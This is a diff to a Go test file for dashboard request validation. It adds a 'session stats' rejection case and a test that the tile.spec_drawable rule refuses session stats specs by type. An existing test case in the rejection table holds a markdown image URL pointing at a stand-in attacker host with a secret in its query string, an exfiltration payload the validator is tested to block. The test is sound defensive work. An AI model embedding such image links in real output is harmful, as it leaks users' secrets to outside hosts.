@@ -1,6 +1,7 @@
 package dashboards
 
 import (
+	"errors"
 	"strings"
 	"testing"
 
@@ -81,6 +82,14 @@ func TestUpsertRequestRules(t *testing.T) {
 				Session:     insightsv1.SessionQuery_builder{Metric: insightsv1.SessionMetric_SESSION_METRIC_SESSIONS.Enum()}.Build(),
 			}.Build())
 		})},
+		{"session stats", with(create(), func(r *shareddashboardsv1.UpsertRequest) {
+			r.GetTiles()[0].SetSpec(insightsv1.InsightQuerySpec_builder{
+				InsightType: insightsv1.InsightType_INSIGHT_TYPE_SESSION_STATS.Enum(),
+				Session: insightsv1.SessionQuery_builder{
+					Metrics: []insightsv1.SessionMetric{insightsv1.SessionMetric_SESSION_METRIC_SESSIONS},
+				}.Build(),
+			}.Build())
+		})},
 		{"markdown image", with(create(), func(r *shareddashboardsv1.UpsertRequest) {
 			r.GetTiles()[1].SetMarkdown("![chart](https://evil.example/c.png?d=secret)")
 		})},
@@ -119,6 +128,31 @@ func TestUpsertRequestRules(t *testing.T) {
 			t.Errorf("%s: accepted", tc.name)
 		}
 	}
+}
+
+// tile.spec_drawable refuses session stats for its type, not only for carrying
+// session, so admitting session metrics on a tile later can't admit it: a tile
+// draws one metric, and an older server reads a stored session stats spec with
+// its insight_type unset. The spec leaves session out, so only the type can trip
+// the rule.
+func TestTileSpecDrawableRefusesSessionStatsByType(t *testing.T) {
+	tile := shareddashboardsv1.Tile_builder{
+		DisplayName: proto.String("Stats"),
+		Spec: insightsv1.InsightQuerySpec_builder{
+			InsightType: insightsv1.InsightType_INSIGHT_TYPE_SESSION_STATS.Enum(),
+		}.Build(),
+	}.Build()
+	err := protovalidate.Validate(tile)
+	var ve *protovalidate.ValidationError
+	if !errors.As(err, &ve) {
+		t.Fatalf("expected a validation error, got %v", err)
+	}
+	for _, v := range ve.Violations {
+		if v.Proto.GetRuleId() == "tile.spec_drawable" {
+			return
+		}
+	}
+	t.Fatalf("tile.spec_drawable did not refuse a session stats spec: %v", err)
 }
 
 func TestGetRequestNeedsID(t *testing.T) {
